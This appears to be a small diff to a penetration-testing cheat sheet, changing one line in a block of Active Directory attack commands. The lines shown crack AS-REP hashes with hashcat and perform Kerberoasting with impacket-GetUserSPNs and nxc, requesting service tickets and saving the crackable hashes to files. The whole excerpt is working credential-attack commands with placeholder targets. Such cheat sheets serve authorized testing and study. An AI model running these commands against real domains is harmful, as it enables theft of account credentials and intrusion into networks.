@@ -1843,7 +1843,7 @@ hashcat -m 18200 asrep.txt $WORDLIST            #AS-REP → 18200
 
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request
-impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request
+impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request -outputfile kerb.txt
 impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request > kerberoast.txt    得到：$krb5tgs$23$...
 
 nxc ldap $DOMAIN -u $USER -p $PASS --kerberoast kerb.txt
